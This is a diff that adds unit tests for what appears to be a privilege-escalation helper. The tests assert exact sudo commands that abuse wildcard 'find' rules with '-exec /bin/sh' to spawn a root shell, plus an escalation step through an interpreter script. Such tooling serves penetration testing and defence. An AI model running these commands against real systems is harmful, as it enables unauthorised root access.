@@ -182,3 +182,22 @@ describe('privesc next steps: command audit fixes', () => {
     expect(first('lua', 'file-read')).toContain('read("*a")');
   });
 });
+
+describe('privesc next steps: find wildcard and interpreter scripts', () => {
+  const steps = (name: string, sudoArgs: string) =>
+    buildEscalationSteps(resolveUnixBinary(name), `/usr/bin/${name}`, 'sudo', { sudoArgs, hasNoPasswd: true }).map((c) => c.command);
+
+  it('puts -exec inside a -name wildcard with paths first', () => {
+    expect(steps('find', '/var/www -name *.log')[1]).toBe('sudo /usr/bin/find /var/www -name x -o -exec /bin/sh \\; -quit -o -name y.log');
+  });
+
+  it('puts -exec after a wildcard path', () => {
+    expect(steps('find', '/var/www/*')[1]).toBe('sudo /usr/bin/find /var/www/ -exec /bin/sh \\; -quit');
+    expect(steps('find', '/var/www/*.log')[1]).toBe('sudo /usr/bin/find /var/www/ -exec /bin/sh \\; -quit -o -name y.log');
+  });
+
+  it('tells you to check and change an interpreter script', () => {
+    const [cmd] = steps('python3', '/opt/scripts/backup.py');
+    expect(cmd).toBe('ls -la /opt/scripts/backup.py /opt/scripts/ && sudo /usr/bin/python3 /opt/scripts/backup.py');
+  });
+});
